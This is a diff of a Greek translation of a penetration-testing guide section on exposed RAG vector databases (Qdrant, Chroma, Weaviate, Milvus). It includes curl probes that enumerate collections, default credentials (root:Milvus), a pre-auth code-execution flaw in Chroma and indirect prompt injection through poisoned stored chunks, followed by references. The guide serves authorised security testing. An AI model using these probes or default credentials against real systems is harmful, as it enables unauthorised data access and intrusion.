-Το RAG αποθηκεύει τμήματα των αρχικών εγγράφων, τα embeddings τους και μεταδεδομένα σε μια vector database, και ο assistant τοποθετεί τα κορυφαία αποτελέσματα στο prompt του. Επομένως, η πρόσβαση ανάγνωσης προκαλεί **leak του απλού κειμένου ιδιωτικών εγγράφων**. Η πρόσβαση εγγραφής επιτρέπει σε έναν attacker να εισαγάγει τμήματα που ανακτώνται αργότερα στα prompts άλλων χρηστών, κάτι που αποτελεί persistent indirect prompt injection (δείτε [AI Prompts](AI-Prompts.md#third-party-or-indirect-prompt-injection)).
+Το RAG αποθηκεύει τμήματα των αρχικών εγγράφων, τις ενσωματώσεις τους και τα μεταδεδομένα σε μια βάση δεδομένων διανυσμάτων, και ο βοηθός τοποθετεί τα κορυφαία αποτελέσματα στην προτροπή του. Επομένως, η πρόσβαση ανάγνωσης διαρρέει το **απλό κείμενο ιδιωτικών εγγράφων**. Η πρόσβαση εγγραφής επιτρέπει στον εισβολέα να εισαγάγει τμήματα που ανακτώνται αργότερα στις προτροπές άλλων χρηστών, κάτι που συνιστά επίμονη έμμεση έγχυση προτροπών (βλ. [AI Prompts](AI-Prompts.md#third-party-or-indirect-prompt-injection)).
 
-Για αυτοφιλοξενούμενες vector databases, ελέγξτε αν έχει ρυθμιστεί authentication ή αν είναι ενεργοποιημένη η ανώνυμη πρόσβαση:
+Για βάσεις δεδομένων διανυσμάτων που φιλοξενούνται τοπικά, ελέγξτε αν έχει ρυθμιστεί ο έλεγχος ταυτότητας ή αν είναι ενεργοποιημένη η ανώνυμη πρόσβαση:
 
-- **Qdrant**: τα self-deployed instances ακούν σε όλες τις διεπαφές χωρίς authentication. Όταν έχει ρυθμιστεί, το key περνά στην κεφαλίδα `api-key` ή ως `Authorization: Bearer`. Μπορεί να υπάρχουν read-only keys και keys ανά collection.<sup>[[11]](#references)</sup>
-- **Chroma**: το authentication είναι απενεργοποιημένο από προεπιλογή. Το token auth χρησιμοποιεί `Authorization` ή `X-Chroma-Token`.<sup>[[29]](#references)</sup>
-- **Weaviate**: τα requests χωρίς credentials πιστοποιούνται ως `user: anonymous` όταν είναι ενεργοποιημένη η ανώνυμη πρόσβαση και αποκτούν όσα permissions έχει αυτός ο χρήστης.<sup>[[30]](#references)</sup>
-- **Milvus**: το authentication είναι απενεργοποιημένο, εκτός αν η ρύθμιση `common.security.authorizationEnabled` έχει την τιμή `true`. Όταν είναι ενεργοποιημένο, ο προεπιλεγμένος χρήστης `root` έχει password `Milvus` και η μορφή του token είναι `username:password`.<sup>[[31]](#references)[[14]](#references)</sup>
+- **Qdrant**: οι αυτοφιλοξενούμενες εγκαταστάσεις δέχονται συνδέσεις σε όλες τις διεπαφές χωρίς έλεγχο ταυτότητας. Όταν έχει ρυθμιστεί, το κλειδί αποστέλλεται στην κεφαλίδα `api-key` ή ως `Authorization: Bearer`. Μπορεί να υπάρχουν κλειδιά μόνο για ανάγνωση και κλειδιά ανά συλλογή.<sup>[[11]](#references)</sup>
+- **Chroma**: ο έλεγχος ταυτότητας είναι απενεργοποιημένος από προεπιλογή. Ο έλεγχος ταυτότητας με διακριτικό χρησιμοποιεί το `Authorization` ή το `X-Chroma-Token`.<sup>[[29]](#references)</sup>
+- **Weaviate**: όταν είναι ενεργοποιημένη η ανώνυμη πρόσβαση, τα αιτήματα χωρίς διαπιστευτήρια ταυτοποιούνται ως `user: anonymous` και αποκτούν τα δικαιώματα που έχει αυτός ο χρήστης.<sup>[[30]](#references)</sup>
+- **Milvus**: ο έλεγχος ταυτότητας είναι απενεργοποιημένος, εκτός αν το `common.security.authorizationEnabled` έχει την τιμή `true`. Όταν είναι ενεργοποιημένος, ο προεπιλεγμένος χρήστης `root` έχει τον κωδικό πρόσβασης `Milvus` και η μορφή του διακριτικού είναι `username:password`.<sup>[[31]](#references)[[14]](#references)</sup>
 
-Μια απόκριση που περιέχει ιδιωτικά δεδομένα χωρίς credentials υποδηλώνει έκθεση. Όταν είναι ενεργοποιημένο το authentication, αξιολογήστε ξεχωριστά τυχόν μη αλλαγμένους προεπιλεγμένους λογαριασμούς:<sup>[[12]](#references)[[10]](#references)[[13]](#references)[[14]](#references)</sup>
+Μια απόκριση που περιέχει ιδιωτικά δεδομένα χωρίς διαπιστευτήρια υποδεικνύει έκθεση. Όταν είναι ενεργοποιημένος ο έλεγχος ταυτότητας, αξιολογήστε ξεχωριστά τυχόν αμετάβλητο προεπιλεγμένο λογαριασμό:<sup>[[12]](#references)[[10]](#references)[[13]](#references)[[14]](#references)</sup>
 
 ```bash
 curl -s http://target:6333/collections
@@ -134,42 +134,42 @@ curl -s 'http://target:<weaviate-port>/v1/objects?limit=3'
 curl -s -X POST http://target:19530/v2/vectordb/collections/list -H 'Authorization: Bearer root:Milvus' -H 'Content-Type: application/json' -d '{}'
 ```
 
-Ελέγξτε αν τα payloads περιέχουν κείμενο εγγράφων, αναγνωριστικά χρηστών ή ονόματα tenant. Για να δείξετε ότι έχετε write access χωρίς να αλλοιώσετε δεδομένα production, δημιουργήστε και διαγράψτε αμέσως μια κενή συλλογή με σαφές όνομα, και μόνο όταν το επιτρέπει το scope.
+Ελέγξτε αν τα ωφέλιμα φορτία περιέχουν κείμενο εγγράφων, αναγνωριστικά χρηστών ή ονόματα μισθωτών. Για να δείξετε ότι υπάρχει δυνατότητα εγγραφής χωρίς να αλλοιώσετε δεδομένα παραγωγής, δημιουργήστε και διαγράψτε αμέσως μια κενή συλλογή με σαφές όνομα, και μόνο όταν το επιτρέπει το εύρος της δοκιμής.
 
-Η αυθεντικοποίηση σε αυτούς τους servers μπορεί επίσης να γίνεται πολύ αργά. Στον Python FastAPI server του Chroma (1.0.0 έως τουλάχιστον 1.5.8, CVE-2026-45829), το route δημιουργίας συλλογής δημιουργούσε το embedding function που παρείχε ο client πριν από τον έλεγχο αυθεντικοποίησης. Μια διαμόρφωση που αναφερόταν σε ένα μοντέλο Hugging Face ελεγχόμενο από τον attacker, με `trust_remote_code: true`, εκτελούσε τον κώδικα του attacker ακόμη κι όταν το αίτημα απορριπτόταν. Το Rust frontend δεν επηρεαζόταν.<sup>[[32]](#references)</sup> Όταν ένα αίτημα περιλαμβάνει διαμόρφωση μοντέλου ή plugin, δοκιμάστε το χωρίς διαπιστευτήρια και παρακολουθήστε αν γίνεται outbound fetch προς το model repository σας.
+Ο έλεγχος ταυτότητας σε αυτούς τους διακομιστές μπορεί επίσης να γίνεται πολύ αργά. Στον διακομιστή FastAPI της Python για το Chroma (1.0.0 έως τουλάχιστον 1.5.8, CVE-2026-45829), η διαδρομή δημιουργίας συλλογής κατασκεύαζε τη συνάρτηση ενσωμάτωσης που παρείχε ο πελάτης πριν από τον έλεγχο ταυτότητας. Μια διαμόρφωση που παρέπεμπε σε μοντέλο Hugging Face ελεγχόμενο από εισβολέα, με `trust_remote_code: true`, εκτελούσε τον κώδικα του εισβολέα ακόμη κι όταν το αίτημα απορριπτόταν. Το frontend Rust δεν επηρεάστηκε.<sup>[[32]](#references)</sup> Όταν ένα αίτημα περιλαμβάνει διαμόρφωση μοντέλου ή πρόσθετου, δοκιμάστε το χωρίς διαπιστευτήρια και παρακολουθήστε για εξερχόμενη λήψη από το αποθετήριο μοντέλων σας.
 
 ## <span class="translation-source-anchor" id="references"></span>Πηγές
 
 - [1] [Συχνές ερωτήσεις για το Ollama](https://github.com/ollama/ollama/blob/main/docs/faq.mdx)
 - [2] [Τεκμηρίωση API του Ollama](https://github.com/ollama/ollama/blob/main/docs/api.md)
 - [3] [README του Langflow](https://github.com/langflow-ai/langflow/blob/main/README.md)
-- [4] [Πηγαίος κώδικας Langflow - endpoints API v1](https://github.com/langflow-ai/langflow/blob/main/src/backend/base/langflow/api/v1/endpoints.py)
-- [5] [Πηγαίος κώδικας Gradio - routes.py](https://github.com/gradio-app/gradio/blob/main/gradio/routes.py)
-- [6] [Πηγαίος κώδικας Gradio - http_server.py](https://github.com/gradio-app/gradio/blob/main/gradio/http_server.py)
-- [7] [Πηγαίος κώδικας Ray - job_head.py](https://github.com/ray-project/ray/blob/master/python/ray/dashboard/modules/job/job_head.py)
+- [4] [Πηγαίος κώδικας του Langflow - τελικά σημεία API v1](https://github.com/langflow-ai/langflow/blob/main/src/backend/base/langflow/api/v1/endpoints.py)
+- [5] [Πηγαίος κώδικας του Gradio - routes.py](https://github.com/gradio-app/gradio/blob/main/gradio/routes.py)
+- [6] [Πηγαίος κώδικας του Gradio - http_server.py](https://github.com/gradio-app/gradio/blob/main/gradio/http_server.py)
+- [7] [Πηγαίος κώδικας του Ray - job_head.py](https://github.com/ray-project/ray/blob/master/python/ray/dashboard/modules/job/job_head.py)
 - [8] [Bishop Fox - Ray, εκδόσεις 2.6.3, 2.8.0](https://bishopfox.com/blog/ray-versions-2-6-3-2-8-0)
-- [9] [Πηγαίος κώδικας Chroma - προεπιλογές Python client](https://github.com/chroma-core/chroma/blob/main/chromadb/__init__.py)
-- [10] [Πηγαίος κώδικας Chroma - routes FastAPI server](https://github.com/chroma-core/chroma/blob/main/chromadb/server/fastapi/__init__.py)
+- [9] [Πηγαίος κώδικας του Chroma - προεπιλογές πελάτη Python](https://github.com/chroma-core/chroma/blob/main/chromadb/__init__.py)
+- [10] [Πηγαίος κώδικας του Chroma - διαδρομές διακομιστή FastAPI](https://github.com/chroma-core/chroma/blob/main/chromadb/server/fastapi/__init__.py)
 - [11] [Qdrant - Ασφάλεια](https://qdrant.tech/documentation/security/)
 - [12] [Προδιαγραφή OpenAPI του Qdrant](https://github.com/qdrant/qdrant/blob/master/docs/redoc/master/openapi.json)
 - [13] [Προδιαγραφή OpenAPI του Weaviate](https://github.com/weaviate/weaviate/blob/main/openapi-specs/schema.json)
-- [14] [Milvus - Σύνδεση σε Milvus Server](https://milvus.io/docs/connect-to-milvus-server.md)
+- [14] [Milvus - Σύνδεση σε διακομιστή Milvus](https://milvus.io/docs/connect-to-milvus-server.md)
 - [15] [Wiz - Probllama: Ευπάθεια απομακρυσμένης εκτέλεσης κώδικα στο Ollama (CVE-2024-37032)](https://www.wiz.io/blog/probllama-ollama-vulnerability-cve-2024-37032)
 - [16] [Dockerfile του Ollama](https://github.com/ollama/ollama/blob/main/Dockerfile)
 - [17] [Τεκμηρίωση Docker του Ollama](https://github.com/ollama/ollama/blob/main/docs/docker.mdx)
-- [18] [Docker - Δημοσίευση και έκθεση θυρών](https://docs.docker.com/get-started/docker-concepts/running-containers/publishing-ports/)
-- [19] [REST API του Ray Jobs](https://docs.ray.io/en/latest/cluster/running-applications/job-submission/rest.html)
-- [20] [Oligo - ShadowRay: Η πρώτη γνωστή εκστρατεία επιθέσεων που στόχευσε workloads AI και αξιοποιήθηκε ενεργά](https://www.oligo.security/blog/shadowray-attack-ai-workloads-actively-exploited-in-the-wild)
-- [21] [Αυθεντικοποίηση token του Ray](https://docs.ray.io/en/latest/ray-security/token-auth.html)
-- [22] [Horizon3.ai - Μη ασφαλές σε οποιαδήποτε ταχύτητα: Κατάχρηση του Python Exec για μη αυθεντικοποιημένο RCE στο Langflow AI](https://horizon3.ai/attack-research/disclosures/unsafe-at-any-speed-abusing-python-exec-for-unauth-rce-in-langflow-ai/)
-- [23] [Πηγαίος κώδικας Langflow - router σύνδεσης](https://github.com/langflow-ai/langflow/blob/main/src/backend/base/langflow/api/v1/login.py)
+- [18] [Docker - Publishing and exposing ports](https://docs.docker.com/get-started/docker-concepts/running-containers/publishing-ports/)
+- [19] [REST API εργασιών του Ray](https://docs.ray.io/en/latest/cluster/running-applications/job-submission/rest.html)
+- [20] [Oligo - ShadowRay: Η πρώτη γνωστή εκστρατεία επίθεσης με στόχο φόρτους εργασίας AI που εκμεταλλεύτηκε συστήματα στον πραγματικό κόσμο](https://www.oligo.security/blog/shadowray-attack-ai-workloads-actively-exploited-in-the-wild)
+- [21] [Έλεγχος ταυτότητας με διακριτικό Ray](https://docs.ray.io/en/latest/ray-security/token-auth.html)
+- [22] [Horizon3.ai - Μη ασφαλές σε κάθε ταχύτητα: Κατάχρηση της Python Exec για απομακρυσμένη εκτέλεση κώδικα χωρίς έλεγχο ταυτότητας στο Langflow AI](https://horizon3.ai/attack-research/disclosures/unsafe-at-any-speed-abusing-python-exec-for-unauth-rce-in-langflow-ai/)
+- [23] [Πηγαίος κώδικας Langflow - δρομολογητής σύνδεσης](https://github.com/langflow-ai/langflow/blob/main/src/backend/base/langflow/api/v1/login.py)
 - [24] [NVD - CVE-2026-9103](https://nvd.nist.gov/vuln/detail/CVE-2026-9103)
 - [25] [NVD - CVE-2026-9198](https://nvd.nist.gov/vuln/detail/CVE-2026-9198)
-- [26] [Horizon3.ai - Εκμετάλλευση ευπαθειών ανάγνωσης αρχείων στο Gradio για κλοπή μυστικών από Hugging Face Spaces](https://horizon3.ai/attack-research/disclosures/exploiting-file-read-vulnerabilities-in-gradio-to-steal-secrets-from-hugging-face-spaces/)
-- [27] [Συμβουλευτική ανακοίνωση Gradio GHSA-6qm2-wpxq-7qh2](https://github.com/gradio-app/gradio/security/advisories/GHSA-6qm2-wpxq-7qh2)
-- [28] [Commit διόρθωσης του Gradio για το `/component_server`](https://github.com/gradio-app/gradio/commit/24a583688046867ca8b8b02959c441818bdb34a2)
-- [29] [Chroma Cookbook - Εγγενής αυθεντικοποίηση Chroma](https://cookbook.chromadb.dev/security/legacy-auth/)
-- [30] [Weaviate - Αυθεντικοποίηση](https://docs.weaviate.io/weaviate/configuration/authentication)
-- [31] [Milvus - Αυθεντικοποίηση πρόσβασης χρηστών](https://milvus.io/docs/authenticate.md)
-- [32] [HiddenLayer - Το ChromaToast σερβιρίστηκε πριν από την αυθεντικοποίηση](https://www.hiddenlayer.com/research/chromatoast-served-pre-auth)
-- [33] [Δελτίο ασφαλείας της IBM - Μη αυθεντικοποιημένη απομακρυσμένη εκτέλεση κώδικα μέσω παράκαμψης αυτόματης σύνδεσης και επικύρωσης κώδικα (CVE-2026-9198)](https://www.ibm.com/support/pages/node/7278927)
+- [26] [Horizon3.ai - Εκμετάλλευση ευπαθειών ανάγνωσης αρχείων στο Gradio για την κλοπή μυστικών από τα Hugging Face Spaces](https://horizon3.ai/attack-research/disclosures/exploiting-file-read-vulnerabilities-in-gradio-to-steal-secrets-from-hugging-face-spaces/)
+- [27] [Ενημερωτικό δελτίο ασφαλείας Gradio GHSA-6qm2-wpxq-7qh2](https://github.com/gradio-app/gradio/security/advisories/GHSA-6qm2-wpxq-7qh2)
+- [28] [Δέσμευση διόρθωσης του Gradio για το `/component_server`](https://github.com/gradio-app/gradio/commit/24a583688046867ca8b8b02959c441818bdb34a2)
+- [29] [Chroma Cookbook - Έλεγχος ταυτότητας εγγενής στο Chroma](https://cookbook.chromadb.dev/security/legacy-auth/)
+- [30] [Weaviate - Έλεγχος ταυτότητας](https://docs.weaviate.io/weaviate/configuration/authentication)
+- [31] [Milvus - Έλεγχος ταυτότητας χρήστη](https://milvus.io/docs/authenticate.md)
+- [32] [HiddenLayer - Το ChromaToast διατέθηκε πριν από τον έλεγχο ταυτότητας](https://www.hiddenlayer.com/research/chromatoast-served-pre-auth)
+- [33] [Δελτίο ασφαλείας της IBM - Απομακρυσμένη εκτέλεση κώδικα χωρίς έλεγχο ταυτότητας μέσω παράκαμψης αυτόματης σύνδεσης και επικύρωσης κώδικα (CVE-2026-9198)](https://www.ibm.com/support/pages/node/7278927)
